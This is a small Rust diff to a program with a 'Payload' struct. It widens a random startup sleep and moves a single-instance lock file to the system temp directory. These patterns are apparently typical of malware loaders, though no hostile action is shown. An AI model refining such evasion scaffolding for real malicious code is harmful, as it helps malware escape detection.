@@ -22,9 +22,9 @@ struct Payload {
 }
 
 fn main() {
-    thread::sleep(Duration::from_secs(rand::thread_rng().gen_range(2..5)));
+    thread::sleep(Duration::from_secs(rand::thread_rng().gen_range(3..8)));
 
-    let mutex_path = format!("C:\\Windows\\Temp\\{}", MUTEX);
+    let mutex_path = format!("{}\\{}", std::env::temp_dir().to_string_lossy(), MUTEX);
     if fs::OpenOptions::new().write(true).create_new(true).open(&mutex_path).is_err() {
         return;
     }
